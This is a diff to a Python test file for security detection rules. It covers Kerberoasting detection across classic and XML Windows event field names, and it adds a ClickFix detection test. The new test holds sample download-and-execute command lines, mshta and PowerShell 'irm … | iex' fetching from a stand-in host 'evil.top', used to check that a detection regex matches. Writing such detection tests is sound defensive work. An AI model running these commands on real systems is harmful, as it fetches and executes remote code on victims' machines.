@@ -56,23 +56,27 @@ def test_certutil():
 
 # ---------- kerberoasting ----------
 def kerberoast(events, min_unique=3):
-    sub = re.search(r'replace\(Account_Name, "([^"]*)", ""\)', KERB).group(1)
+    sub = re.search(r'replace\(coalesce\(Account_Name, TargetUserName\), "([^"]*)", ""\)', KERB).group(1)
     allow = re.search(r'NOT in\(acct, ([^)]*)\)', KERB).group(1)
     allow = {a.strip().strip('"') for a in allow.split(",")}
     groups = defaultdict(set)
-    for e in events:
-        if e["enc"] != "0x17" or e["svc"].endswith("$") or e["svc"] == "krbtgt":
+    for e in events:  # mirrors the coalesce() of classic and XML field names
+        enc = e.get("Ticket_Encryption_Type") or e.get("TicketEncryptionType")
+        svc = e.get("Service_Name") or e.get("ServiceName")
+        if enc != "0x17" or svc.endswith("$") or svc == "krbtgt":
             continue
-        acct = re.sub(sub, "", e["acct"]).lower()
-        ip = e["ip"].replace("::ffff:", "")
+        acct = re.sub(sub, "", e.get("Account_Name") or e.get("TargetUserName")).lower()
+        ip = (e.get("Client_Address") or e.get("IpAddress")).replace("::ffff:", "")
         if acct.endswith("$") or ip == "::1" or acct in allow:
             continue
-        groups[(e["t"] // 600, acct, ip)].add(e["svc"])
+        groups[(e["t"] // 600, acct, ip)].add(svc)
     return {k[1] for k, v in groups.items() if len(v) >= min_unique}
 
 
-def ev(acct, svc, ip="::ffff:10.0.0.5", enc="0x17", t=0):
-    return dict(acct=acct, svc=svc, ip=ip, enc=enc, t=t)
+def ev(acct, svc, ip="::ffff:10.0.0.5", enc="0x17", t=0, xml=False):
+    if xml:
+        return dict(TargetUserName=acct, ServiceName=svc, IpAddress=ip, TicketEncryptionType=enc, t=t)
+    return dict(Account_Name=acct, Service_Name=svc, Client_Address=ip, Ticket_Encryption_Type=enc, t=t)
 
 
 def test_kerberoast():
@@ -84,8 +88,10 @@ def test_kerberoast():
         + [ev("carol@CORP.LOCAL", s, enc="0x12") for s in ("a", "b", "c")]      # AES, not RC4
         + [ev("dave@CORP.LOCAL", s, ip="::1") for s in ("a", "b", "c")]         # loopback
         + [ev("erin@CORP.LOCAL", "a", t=0), ev("erin@CORP.LOCAL", "b", t=599), ev("erin@CORP.LOCAL", "c", t=601)]  # split by bucket
+        + [ev("frank", s, xml=True) for s in ("sql", "backup", "web")]          # XML-rendered roaster, no @DOMAIN
+        + [ev("WS02$", s, xml=True) for s in ("a", "b", "c")]                   # XML-rendered machine acct
     )
-    assert kerberoast(events) == {"alice"}, kerberoast(events)
+    assert kerberoast(events) == {"alice", "frank"}, kerberoast(events)
 
 
 # ---------- LSASS ----------
@@ -132,6 +138,20 @@ def test_lsass():
     ]
     for image, cmd, want in cases:
         assert lsass(image, cmd) == want, (cmd, lsass(image, cmd), want)
+
+
+# ---------- ClickFix ----------
+def test_clickfix_labels():
+    text = (ROOT / "cql/command-and-control/clickfix-runmru-powershell-c2.cql").read_text()
+    line = next(l for l in text.splitlines() if "Remote Script Fetch" in l)
+    rx = re.search(r"CommandLine=/(.*)/i \|", line).group(1)
+    for cmd in (
+        r'"C:\Windows\System32\mshta.exe" https://evil.top/x.hta',
+        r"powershell -c irm 'https://evil.top/a' | iex",
+        r'powershell -w h -c "irm https://evil.top/a|iex"',
+    ):
+        assert re.search(rx, cmd, re.I), cmd
+    assert not re.search(rx, "powershell -c Get-Date", re.I)
 
 
 if __name__ == "__main__":
